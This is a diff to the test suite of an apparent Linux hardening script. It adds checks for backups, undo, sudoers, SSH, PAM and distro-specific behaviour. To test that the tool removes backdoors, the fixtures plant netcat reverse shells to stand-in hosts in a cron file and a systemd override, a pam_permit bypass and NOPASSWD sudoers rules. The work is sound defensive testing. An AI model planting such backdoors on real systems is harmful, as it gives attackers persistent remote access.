@@ -38,7 +38,8 @@ packages)
   check "a normal purge still works" no pkg_installed hydra
   check "...and is reported" out '^\[FIXED\].*hydra'
   setsid bash -c 'source "$0"; setup_colors; init_workdir; MODE=apply; remove_packages netcat-openbsd' "$S" > /tmp/out 2>&1 </dev/null
-  check "metapackages are not removed without a yes" pkg_installed ubuntu-minimal
+  if apt-cache show ubuntu-minimal >/dev/null 2>&1; then check "metapackages are not removed without a yes" pkg_installed ubuntu-minimal; fi
+  for p in gnome gnome-games task-gnome-desktop cinnamon-desktop-environment mint-meta-core; do check "$p counts as a metapackage" grep -qE "$META_PKG_RE" <<< "$p"; done
   for p in python3-impacket aptitude bash-completion; do check "$p is not mistaken for a protected package" no grep -qE "$PROTECTED_PKG_RE" <<< "$p"; done
   for p in python3 python3.12 apt sudo linux-image-6.8.0-1-generic; do check "$p is protected" grep -qE "$PROTECTED_PKG_RE" <<< "$p"; done
   ;;
@@ -63,6 +64,7 @@ backdoors-mawk|backdoors-gawk)
   check "--undo restores .bashrc" grep -q '^nc -lvp 6666' /home/bob/.bashrc
   ;;
 sudoers)
+  rm -f /etc/sudoers.d/mint*   # Mint's own rules are allowed to stay (see "distro"), but would confuse this test
   conf ssh; mkdir /opt/x
   echo "#$(id -u bob) ALL=(ALL) NOPASSWD: ALL" > /etc/sudoers.d/a_uid
   echo 'bob ALL=(ALL) NOPASSWD: /usr/bin/id, NOPASSWD: /usr/bin/vim' > /etc/sudoers.d/b_double
@@ -171,6 +173,78 @@ files)
   bash "$S" --undo "$(last_run)" --no-color </dev/null >/dev/null
   check "--undo brings the media back" grep -q keep /home/bob/song.mp3
   ;;
+truth)
+  load; MODE=apply; F=/tmp/out
+  EDIT_ERR=0; try false; finding FIXED "x" > $F; check "a failed change is not called FIXED" out '^\[WARN\].*NOT'
+  finding FIXED "y" > $F; check "the next good change is" out '^\[FIXED\]'
+  ( BACKUP_DIR=/proc/nope; set_kv_file /etc/login.defs ZZTEST " " 1 ) > $F 2>&1; check "no backup, no edit" no grep -q ZZTEST /etc/login.defs
+  check "...and the run stops" out 'Could not back up'
+  finding INFO $'a\n[FIXED] fake' > $F; check "a file name cannot fake a second message" test "$(wc -l < $F)" = 1
+  conf ssh
+  echo 'account sufficient pam_permit.so' >> /etc/pam.d/common-account
+  run 'pam_permit' --apply --only passwords
+  check "PAM backdoor in an account line is removed" no grep -qE '^account[[:space:]]+sufficient' /etc/pam.d/common-account
+  printf 'PermitRootLogin=yes\nPermitEmptyPasswords=yes\nMatch Address 0.0.0.0/0\n PermitRootLogin=yes\n' > /etc/ssh/sshd_config
+  run NOPE --audit --only ssh
+  check "sshd_config with Key=value is understood" out 'root login'
+  check "...in Match blocks too" out 'Match block'
+  for i in $(seq 70); do : > "/home/bob/w$i"; done; chmod 666 /home/bob/w*
+  run 'world-writable bit' --apply --only permissions
+  check "all 70 world-writable files are fixed" test "$(find /home/bob -perm -0002 -type f | wc -l)" = 0
+  ;;
+hooks)
+  conf ssh; mkdir -p /etc/systemd/system/ssh.service.d
+  C="$(dpkg-query -W -f='${Conffiles}\n' | awk '$1 ~ "^/etc/cron.daily/" {print $1; exit}')"
+  echo 'nc -e /bin/sh 1.2.3.4 9' >> "$C"
+  printf '[Service]\nExecStartPre=/bin/nc -e /bin/sh 6.6.6.6 1\n' > /etc/systemd/system/ssh.service.d/o.conf
+  run 'suspicious line' --apply --only backdoors
+  check "backdoor in a packaged cron file ($C) is disabled" no grep -qE '^nc ' "$C"
+  check "backdoor in a systemd override is disabled" no grep -qE '^ExecStartPre' /etc/systemd/system/ssh.service.d/o.conf
+  ;;
+lockout)
+  useradd -m -u 900 -s /bin/bash carol; usermod -aG sudo carol; echo 'root:Root!Pass2026x' | chpasswd -c SHA512
+  echo 'carol ALL=(ALL) NOPASSWD:ALL' > /etc/sudoers.d/90-cloud; chmod 440 /etc/sudoers.d/90-cloud
+  printf 'AUTHORIZED_ADMINS="carol alice"\nAUTHORIZED_USERS="bob"\nCRITICAL_SERVICES="ssh"' > /root/t.conf   # no final newline
+  export SUDO_USER=carol; run NOPE --apply --yes --only users,sudoers
+  check "admin without a password keeps sudo" su carol -c 'sudo -n true'
+  check "root is not locked then" grep -q '^root:\$' /etc/shadow
+  check "admin with a low UID keeps the shell" grep -qE '^carol:.*:/bin/bash$' /etc/passwd
+  check "last config line without a newline is read" out 'Critical Services: +ssh'
+  echo 'carol:Good!Pass2026x' | chpasswd -c SHA512; run NOPE --apply --yes --only users,sudoers
+  check "with a password, NOPASSWD is removed" no grep -qE '^[^#]*NOPASSWD' /etc/sudoers.d/90-cloud
+  unset SUDO_USER; mkdir -p /run/sshd; /usr/sbin/sshd; printf 'AUTHORIZED_ADMINS="alice"\n' > /root/t.conf
+  run NOPE --apply --yes --only firewall
+  check "--yes does not close a running SSH without asking" out 'Enforce UFW.*\[y/N\]'
+  ;;
+undo)
+  conf ssh; chmod 755 /home/alice; mkdir /opt/ww; chmod 777 /opt/ww; echo x > /opt/ww/f; chmod 666 /opt/ww/f
+  T=$'/home/bob/my\tsong.mp3'; echo tab > "$T"; mkdir -p $'/home/bob/a\n/usr/local/keep' /usr/local/keep; echo x > $'/home/bob/a\n/usr/local/keep/x.mp3'; echo keep > /usr/local/keep/x.mp3
+  snap() { { find /etc /home /opt /usr/local -printf '%m %u:%g %p\n'; find /etc /home /opt /usr/local -type f -exec md5sum {} +; } | grep -vE '/etc/(passwd|shadow|group|gshadow)-$' | sort; }
+  snap > /tmp/a
+  run '^(?!.*(purge|upgrade|authorized_keys)).*$' --apply --only passwords,sudoers,permissions,ssh,files,desktop
+  check "(changes were made)" out 'FIXED: [1-9]'
+  check "a newline in a name does not delete another file" test -e /usr/local/keep/x.mp3
+  check "media with a newline in its name is deleted" no test -e $'/home/bob/a\n/usr/local/keep/x.mp3'
+  bash "$S" --undo "$(last_run)" --no-color </dev/null > /tmp/undo; snap > /tmp/b
+  check "--undo brings back every file, mode and owner" diff /tmp/a /tmp/b
+  diff /tmp/a /tmp/b | head -8
+  for o in --undo --config --only; do timeout 5 bash "$S" $o >/dev/null 2>&1; check "$o without a value stops at once" test $? = 1; done
+  bash "$S" --undo ../../etc >/dev/null 2>&1; check "--undo refuses a path" test $? = 1
+  ;;
+distro)
+  load; . /etc/os-release
+  check "a country mirror counts" has_suite bookworm 'deb http://ftp.us.debian.org/debian bookworm main contrib'
+  check "bookworm-updates is not bookworm" no has_suite bookworm 'deb http://deb.debian.org/debian bookworm-updates main'
+  check "Docker's own repository is not Debian" no has_suite bookworm 'deb https://download.docker.com/linux/debian bookworm stable'
+  check "a line with options counts" has_suite jammy-security 'deb [arch=amd64] http://security.ubuntu.com/ubuntu/ jammy-security main restricted'
+  check "Suites: lines count" has_suite bookworm-updates 'Suites: bookworm bookworm-updates'
+  conf ssh; sum() { cat /etc/apt/sources.list /etc/apt/sources.list.d/* 2>/dev/null | md5sum; }; b="$(sum)"
+  run 'repo' --apply --only updates
+  check "$ID: stock package sources are left alone" test "$b" = "$(sum)"
+  b="$(cat /etc/sudoers.d/* | md5sum)"; run 'Sanitize|unexpected' --apply --only sudoers
+  check "$ID: stock sudoers files are left alone" test "$b" = "$(cat /etc/sudoers.d/* | md5sum)"
+  check "$ID: no HIGH or CRITICAL there" no out '^\[(HIGH|CRITICAL)'
+  ;;
 unit)
   load; MODE=apply
   is() { [[ "$1" == "$2" ]]; }
@@ -192,7 +266,15 @@ H
   for s in nginx proftpd postgresql; do check "$s is not protected by accident" no is_critical_service $s; done
   A="22/tcp 80/tcp 443/tcp"
   for r in 'ufw allow 22/tcp' 'ufw allow 80,443/tcp' 'ufw allow from 10.0.0.0/8 to any port 22 proto tcp' 'ufw allow OpenSSH' "ufw allow 'Apache Full'"; do check "firewall rule expected: $r" ufw_rule_expected "$r" "$A"; done
-  for r in 'ufw allow 2222/tcp' 'ufw allow 8080/tcp' 'ufw allow 22,4444/tcp' 'ufw allow 6000:6010/tcp' 'ufw allow from 6.6.6.6' 'ufw allow Samba' 'ufw route allow 4444'; do check "firewall rule reported: $r" no ufw_rule_expected "$r" "$A"; done
+  for r in 'ufw allow 2222/tcp' 'ufw allow 8080/tcp' 'ufw allow 22,4444/tcp' 'ufw allow 6000:6010/tcp' 'ufw allow from 6.6.6.6' 'ufw allow Samba' 'ufw route allow 4444' "ufw allow 4444 comment 'for port 22'"; do check "firewall rule reported: $r" no ufw_rule_expected "$r" "$A"; done
+  cat > /tmp/t.html <<'H'
+<h2>Authorized Administrators</h2><table><tr><th>Username</th><th>Password</th></tr><tr><td>jim</td><td>x1!</td></tr><tr><td>pam</td><td>Secret9</td></tr></table>
+<h2>Authorized Users</h2><table><tr><td>dwight</td><td>Sales</td></tr></table>
+<h3>Critical Services</h3><ul><li>Domain Name Service</li><li>File sharing</li><li>The company needs these:</li></ul>
+H
+  parse_readme_file /tmp/t.html
+  check "README tables" is "$AUTHORIZED_ADMINS|$AUTHORIZED_USERS" "jim pam|dwight"
+  for s in bind9 samba; do check "$s is recognised from a description" is_critical_service $s; done
   HAS_SYSTEMD=1
   systemctl() { case "$1" in is-active) [[ "$3" == mysql ]] ;; restart) echo "$2" >> /tmp/restarted ;; esac; }
   restart_active /tmp/x mariadb mysql
